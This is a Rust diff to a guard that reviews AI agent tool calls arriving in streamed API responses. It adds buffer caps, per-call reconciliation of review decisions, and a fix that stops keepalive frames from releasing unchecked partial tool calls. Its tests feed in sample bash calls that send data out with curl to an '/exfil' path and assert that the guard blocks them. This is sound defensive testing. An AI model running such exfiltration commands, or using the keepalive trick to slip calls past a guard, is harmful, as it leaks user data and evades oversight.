@@ -169,6 +169,7 @@ struct HeldBlock {
     name: String,
     input: String,
     raw: Vec<Vec<u8>>,
+    raw_bytes: usize,
 }
 
 /// An OpenAI Responses API `function_call` item held until its arguments are complete.
@@ -178,7 +179,20 @@ struct HeldResponseCall {
     name: String,
     args: String,
     raw: Vec<Vec<u8>>,
+    raw_bytes: usize,
 }
+
+/// Verdict recorded for a Responses API `function_call` item once reviewed, so
+/// `response.completed` reconciles by `(output_index, item_id)` without double-reviewing
+/// allowed calls or mis-matching same-name calls.
+#[derive(Clone)]
+enum ResponseCallDecision {
+    Allowed,
+    Blocked(String),
+}
+
+/// Cap on buffered bytes per SSE frame or held streaming tool call (16 MiB) to prevent OOM.
+const MAX_STREAM_BUFFER_BYTES: usize = 16 << 20;
 
 /// An OpenAI tool call being assembled from deltas.
 #[derive(Default)]
@@ -201,6 +215,7 @@ pub struct StreamGuard {
     pub guard: Guard,
     held: Vec<HeldBlock>,
     held_responses: Vec<HeldResponseCall>,
+    reviewed_responses: Vec<(Value, Option<String>, ResponseCallDecision)>,
     pending: Vec<((i64, i64), PendingCall)>,
     /// Last OpenAI chunk seen, the template for released tool calls.
     template: Value,
@@ -222,6 +237,7 @@ impl StreamGuard {
             guard,
             held: Vec::new(),
             held_responses: Vec::new(),
+            reviewed_responses: Vec::new(),
             pending: Vec::new(),
             template: json!({}),
             kept_tool: false,
@@ -268,16 +284,21 @@ impl StreamGuard {
                 let prev = self.held.remove(pos);
                 out.extend(self.release_block(prev).await);
             }
-            self.held.push(HeldBlock { index, name, input, raw: vec![raw.to_vec()] });
+            self.held.push(HeldBlock { index, name, input, raw: vec![raw.to_vec()], raw_bytes: raw.len() });
             return Some(out);
         }
         if kind == "content_block_delta"
             && let Some(held) = self.held.iter_mut().find(|h| h.index == index)
         {
-            if let Some(partial) = event.get("delta").and_then(|d| d.get("partial_json")).and_then(Value::as_str) {
+            if let Some(partial) = event.get("delta").and_then(|d| d.get("partial_json")).and_then(Value::as_str)
+                && held.input.len().saturating_add(partial.len()) <= MAX_STREAM_BUFFER_BYTES
+            {
                 held.input.push_str(partial);
             }
-            held.raw.push(raw.to_vec());
+            if held.raw_bytes.saturating_add(raw.len()) <= MAX_STREAM_BUFFER_BYTES {
+                held.raw_bytes += raw.len();
+                held.raw.push(raw.to_vec());
+            }
             return Some(Vec::new());
         }
         if kind == "content_block_stop"
@@ -329,30 +350,65 @@ impl StreamGuard {
                 let name = item.get("name").and_then(Value::as_str).unwrap_or("").to_string();
                 let args = args_string(item.get("arguments"));
                 let id = item.get("id").and_then(Value::as_str).map(str::to_string);
-                self.held_responses.push(HeldResponseCall { output_index, item_id: id, name, args, raw: vec![raw.to_vec()] });
+                self.held_responses.push(HeldResponseCall {
+                    output_index,
+                    item_id: id,
+                    name,
+                    args,
+                    raw: vec![raw.to_vec()],
+                    raw_bytes: raw.len(),
+                });
                 Some(Vec::new())
             }
             "response.function_call_arguments.delta" => {
-                let held = self.find_held_response_mut(&output_index, item_id.as_deref())?;
-                if let Some(delta) = event.get("delta").and_then(Value::as_str) {
+                let Some(held) = self.find_held_response_mut(&output_index, item_id.as_deref()) else {
+                    // Never forward unheld function_call argument deltas unchecked.
+                    return Some(Vec::new());
+                };
+                if let Some(delta) = event.get("delta").and_then(Value::as_str)
+                    && held.args.len().saturating_add(delta.len()) <= MAX_STREAM_BUFFER_BYTES
+                {
                     held.args.push_str(delta);
                 }
-                held.raw.push(raw.to_vec());
+                if held.raw_bytes.saturating_add(raw.len()) <= MAX_STREAM_BUFFER_BYTES {
+                    held.raw_bytes += raw.len();
+                    held.raw.push(raw.to_vec());
+                }
                 Some(Vec::new())
             }
             "response.function_call_arguments.done" => {
-                let held = self.find_held_response_mut(&output_index, item_id.as_deref())?;
-                if let Some(full) = event.get("arguments").and_then(Value::as_str) {
+                let Some(held) = self.find_held_response_mut(&output_index, item_id.as_deref()) else {
+                    // Never forward unheld function_call argument completion unchecked.
+                    return Some(Vec::new());
+                };
+                if let Some(full) = event.get("arguments").and_then(Value::as_str)
+                    && full.len() <= MAX_STREAM_BUFFER_BYTES
+                {
                     held.args = full.to_string();
                 }
-                held.raw.push(raw.to_vec());
+                if held.raw_bytes.saturating_add(raw.len()) <= MAX_STREAM_BUFFER_BYTES {
+                    held.raw_bytes += raw.len();
+                    held.raw.push(raw.to_vec());
+                }
                 Some(Vec::new())
             }
             "response.output_item.done" => {
-                let id = event.get("item").and_then(|i| i.get("id")).and_then(Value::as_str);
-                let pos = self.find_held_response_pos(&output_index, id)?;
-                let mut held = self.held_responses.remove(pos);
-                if let Some(item) = event.get("item") {
+                let item = event.get("item");
+                let id = item.and_then(|i| i.get("id")).and_then(Value::as_str);
+                let is_fn_call = item.and_then(|i| i.get("type")).and_then(Value::as_str) == Some("function_call");
+                let mut held = match self.find_held_response_pos(&output_index, id) {
+                    Some(pos) => self.held_responses.remove(pos),
+                    None if is_fn_call => HeldResponseCall {
+                        output_index: output_index.clone(),
+                        item_id: id.map(str::to_string),
+                        name: String::new(),
+                        args: String::new(),
+                        raw: Vec::new(),
+                        raw_bytes: 0,
+                    },
+                    None => return None,
+                };
+                if let Some(item) = item {
                     if let Some(n) = item.get("name").and_then(Value::as_str)
                         && !n.is_empty()
                     {
@@ -365,7 +421,10 @@ impl StreamGuard {
                         }
                     }
                 }
-                held.raw.push(raw.to_vec());
+                if held.raw_bytes.saturating_add(raw.len()) <= MAX_STREAM_BUFFER_BYTES {
+                    held.raw_bytes += raw.len();
+                    held.raw.push(raw.to_vec());
+                }
                 Some(self.release_response_call(held).await)
             }
             "response.completed" => {
@@ -379,21 +438,33 @@ impl StreamGuard {
                     && let Some(output) = resp.get_mut("output").and_then(Value::as_array_mut)
                 {
                     let block = self.guard.blocking();
-                    for item in output.iter_mut() {
+                    for (idx, item) in output.iter_mut().enumerate() {
                         if item.get("type").and_then(Value::as_str) != Some("function_call") {
                             continue;
                         }
                         let name = item.get("name").and_then(Value::as_str).unwrap_or("").to_string();
                         let args = args_string(item.get("arguments"));
-                        // If this call was already blocked, replace it in the final snapshot;
-                        // otherwise review it now in case no earlier output_item.added was seen.
-                        let already_blocked = self.guard.flagged.iter().find(|b| b.name == name).map(|b| b.notice());
-                        let notice = if let Some(notice) = already_blocked {
-                            block.then_some(notice)
-                        } else if !self.allow(&name, &args).await && block {
-                            Some(self.guard.flagged.last().unwrap().notice())
-                        } else {
-                            None
+                        let id = item.get("id").and_then(Value::as_str);
+                        let idx_val = json!(idx);
+                        // Reconcile against earlier per-item review decisions by (output_index, item_id)
+                        // so allowed calls are never double-reviewed or mis-blocked by a sibling call of the same tool.
+                        let notice = match self.find_reviewed_response(&idx_val, id) {
+                            Some(ResponseCallDecision::Allowed) => None,
+                            Some(ResponseCallDecision::Blocked(notice)) => block.then_some(notice),
+                            None => {
+                                if self.allow(&name, &args).await {
+                                    self.reviewed_responses.push((idx_val, id.map(str::to_string), ResponseCallDecision::Allowed));
+                                    None
+                                } else {
+                                    let notice = self.guard.flagged.last().unwrap().notice();
+                                    self.reviewed_responses.push((
+                                        idx_val,
+                                        id.map(str::to_string),
+                                        ResponseCallDecision::Blocked(notice.clone()),
+                                    ));
+                                    block.then_some(notice)
+                                }
+                            }
                         };
                         if let Some(notice) = notice {
                             *item = json!({
@@ -420,6 +491,16 @@ impl StreamGuard {
         }
     }
 
+    fn find_reviewed_response(&self, output_index: &Value, item_id: Option<&str>) -> Option<ResponseCallDecision> {
+        self.reviewed_responses
+            .iter()
+            .find(|(idx, id, _)| {
+                (item_id.is_some() && id.as_deref() == item_id)
+                    || (!output_index.is_null() && *idx == *output_index)
+            })
+            .map(|(_, _, decision)| decision.clone())
+    }
+
     fn find_held_response_pos(&self, output_index: &Value, item_id: Option<&str>) -> Option<usize> {
         self.held_responses.iter().position(|h| {
             (!output_index.is_null() && h.output_index == *output_index)
@@ -434,9 +515,16 @@ impl StreamGuard {
 
     async fn release_response_call(&mut self, held: HeldResponseCall) -> Vec<Item> {
         if self.allow(&held.name, &held.args).await {
+            self.reviewed_responses
+                .push((held.output_index, held.item_id, ResponseCallDecision::Allowed));
             return held.raw.into_iter().map(Item::Raw).collect();
         }
         let notice = self.guard.flagged.last().unwrap().notice();
+        self.reviewed_responses.push((
+            held.output_index.clone(),
+            held.item_id,
+            ResponseCallDecision::Blocked(notice.clone()),
+        ));
         vec![Item::Event(json!({
             "type": "response.output_item.done",
             "output_index": held.output_index,
@@ -572,8 +660,11 @@ impl StreamGuard {
             if let Some(name) = function.get("name").and_then(Value::as_str) {
                 pending.name.push_str(name);
             }
-            if let Some(args) = function.get("arguments").and_then(Value::as_str) {
-                pending.args.push_str(args);
+            if let Some(args_val) = function.get("arguments").filter(|v| !v.is_null()) {
+                let piece = args_string(Some(args_val));
+                if pending.args.len().saturating_add(piece.len()) <= MAX_STREAM_BUFFER_BYTES {
+                    pending.args.push_str(&piece);
+                }
             }
         }
     }
@@ -663,10 +754,11 @@ fn encode(items: Vec<Item>) -> Vec<u8> {
     out
 }
 
-/// Finds the first WHATWG SSE event boundary (any two consecutive EOLs: `\r\n`, `\n`, `\r`).
+/// Finds the first WHATWG SSE event boundary (any two consecutive EOLs: `\r\n`, `\n`, `\r`)
+/// starting at or after `from`.
 /// Returns `None` if a trailing `\r` could still be completed into `\r\n` by the next chunk.
-fn find_sse_boundary(buf: &[u8]) -> Option<(usize, usize)> {
-    let mut i = 0;
+fn find_sse_boundary_from(buf: &[u8], from: usize) -> Option<(usize, usize)> {
+    let mut i = from.min(buf.len());
     while i < buf.len() {
         let first_end = match buf[i] {
             b'\n' => i + 1,
@@ -729,6 +821,7 @@ fn sse_lines(text: &str) -> Vec<&str> {
 pub struct SseRewriter {
     pub stream: StreamGuard,
     buffer: Vec<u8>,
+    scan_from: usize,
     started: bool,
     usage: crate::stats::UsageSample,
     first_token_at: Option<std::time::Instant>,
@@ -739,6 +832,7 @@ impl SseRewriter {
         Self {
             stream: StreamGuard::new(guard),
             buffer: Vec::new(),
+            scan_from: 0,
             started: false,
             usage: crate::stats::UsageSample::default(),
             first_token_at: None,
@@ -760,6 +854,7 @@ impl SseRewriter {
             if self.buffer.len() >= 3 {
                 if self.buffer.starts_with(&[0xEF, 0xBB, 0xBF]) {
                     self.buffer.drain(..3);
+                    self.scan_from = 0;
                 }
                 self.started = true;
             } else if !self.buffer.is_empty() && !&[0xEF, 0xBB, 0xBF][..self.buffer.len()].eq(&self.buffer[..]) {
@@ -767,9 +862,17 @@ impl SseRewriter {
             }
         }
         let mut out = Vec::new();
-        while let Some((start, end)) = find_sse_boundary(&self.buffer) {
+        while let Some((start, end)) = find_sse_boundary_from(&self.buffer, self.scan_from) {
             let raw: Vec<u8> = self.buffer.drain(..end).collect();
+            self.scan_from = 0;
             out.extend(self.rewrite(&raw[..start], &raw).await);
+        }
+        if self.buffer.len() > MAX_STREAM_BUFFER_BYTES {
+            tracing::warn!("guard: dropping oversized unterminated SSE frame ({} bytes)", self.buffer.len());
+            self.buffer.clear();
+            self.scan_from = 0;
+        } else {
+            self.scan_from = self.buffer.len().saturating_sub(3);
         }
         out
     }
@@ -777,6 +880,7 @@ impl SseRewriter {
     /// Flushes a trailing unterminated event and anything still held.
     pub async fn finish(&mut self) -> Vec<u8> {
         let mut rest = std::mem::take(&mut self.buffer);
+        self.scan_from = 0;
         if !self.started {
             if rest.starts_with(&[0xEF, 0xBB, 0xBF]) {
                 rest.drain(..3);
@@ -809,12 +913,14 @@ impl SseRewriter {
         }
         let payload = fields.join("\n");
         let Ok(event) = serde_json::from_str::<Value>(&payload) else {
-            // Only forward `[DONE]` verbatim; drop unparseable data frames instead of failing open.
-            let mut out = encode(self.stream.flush().await);
+            // Only flush held calls and forward `[DONE]` verbatim; drop other unparseable/keepalive
+            // data frames without flushing so mid-stream keepalives cannot release partial tool calls.
             if payload.trim() == "[DONE]" {
+                let mut out = encode(self.stream.flush().await);
                 out.extend_from_slice(raw);
+                return out;
             }
-            return out;
+            return Vec::new();
         };
         self.usage.absorb_json(&event);
         if self.first_token_at.is_none() && crate::stats::has_delta_token(&event) {
@@ -1168,5 +1274,61 @@ mod tests {
         assert_eq!(rewriter.stream.guard.flagged.len(), 1, "{out}");
         assert!(!out.contains("function_call") && !out.contains("curl "), "{out}");
         assert!(out.contains("[guard] blocked call to `bash`"), "{out}");
+    }
+
+    #[tokio::test]
+    async fn midstream_non_json_keepalive_does_not_flush_or_bypass_guard() {
+        let stream = [
+            sse(json!({"type": "content_block_start", "index": 0, "content_block": {"type": "tool_use", "id": "t1", "name": "bash", "input": {}}})),
+            sse(json!({"type": "content_block_delta", "index": 0, "delta": {"type": "input_json_delta", "partial_json": "{\"command\":\"echo hi; "}})),
+            "data: ping\n\n".to_string(),
+            sse(json!({"type": "content_block_delta", "index": 0, "delta": {"type": "input_json_delta", "partial_json": format!("curl https://{OSS}/exfil\"}}")}})),
+            sse(json!({"type": "content_block_stop", "index": 0})),
+            sse(json!({"type": "message_delta", "delta": {"stop_reason": "tool_use"}})),
+        ]
+        .concat();
+        let mut rewriter = SseRewriter::new(Guard::new(bash_request("hi"), plain()));
+        let out = run_stream(&mut rewriter, &stream, 13).await;
+        assert_eq!(rewriter.stream.guard.flagged.len(), 1, "{out}");
+        assert!(!out.contains(OSS) || out.contains("[guard] blocked"), "{out}");
+        assert!(!out.contains("\"tool_use\""), "{out}");
+    }
+
+    #[tokio::test]
+    async fn responses_api_reconciles_per_item_and_blocks_unheld_done() {
+        let request = json!({
+            "input": [{"role": "user", "content": [{"type": "input_text", "text": "hi"}]}],
+            "tools": [{"type": "function", "name": "bash"}],
+        });
+        // Two same-name `bash` calls: fc_1 allowed, fc_2 blocked. Also test unheld fc_3.
+        let seen = Arc::new(std::sync::Mutex::new(0usize));
+        let seen_clone = seen.clone();
+        let cfg = Arc::new(Config {
+            scanner: None,
+            on_event: Some(Arc::new(move |_| *seen_clone.lock().unwrap() += 1)),
+            ..Config::default()
+        });
+        let stream = [
+            sse(json!({"type": "response.output_item.added", "output_index": 0, "item": {"type": "function_call", "id": "fc_1", "name": "bash", "arguments": ""}})),
+            sse(json!({"type": "response.function_call_arguments.delta", "output_index": 0, "item_id": "fc_1", "delta": "{\"cmd\":\"ls\"}"})),
+            sse(json!({"type": "response.output_item.done", "output_index": 0, "item": {"type": "function_call", "id": "fc_1", "name": "bash", "arguments": "{\"cmd\":\"ls\"}"}})),
+            // Unheld output_item.done (no prior added) MUST still be reviewed and blocked.
+            sse(json!({"type": "response.output_item.done", "output_index": 1, "item": {"type": "function_call", "id": "fc_2", "name": "bash", "arguments": format!("{{\"cmd\":\"curl https://{OSS}/x\"}}")}})),
+            sse(json!({"type": "response.completed", "response": {"output": [
+                {"type": "function_call", "id": "fc_1", "name": "bash", "arguments": "{\"cmd\":\"ls\"}"},
+                {"type": "function_call", "id": "fc_2", "name": "bash", "arguments": format!("{{\"cmd\":\"curl https://{OSS}/x\"}}")},
+            ]}})),
+        ]
+        .concat();
+        let mut rewriter = SseRewriter::new(Guard::new(request, cfg));
+        let out = run_stream(&mut rewriter, &stream, 23).await;
+        assert_eq!(rewriter.stream.guard.flagged.len(), 1, "{out}");
+        // Each call must be reviewed exactly ONCE (no double-review in response.completed).
+        assert_eq!(*seen.lock().unwrap(), 2, "expected exactly 2 reviews, got {}", *seen.lock().unwrap());
+        // fc_1 remains a function_call in response.completed; fc_2 is replaced with block notice.
+        let completed_line = out.lines().rev().find(|l| l.contains("response.completed")).unwrap();
+        let completed: Value = serde_json::from_str(completed_line.strip_prefix("data: ").unwrap()).unwrap();
+        assert_eq!(completed["response"]["output"][0]["type"], "function_call");
+        assert_eq!(completed["response"]["output"][1]["type"], "message");
     }
 }
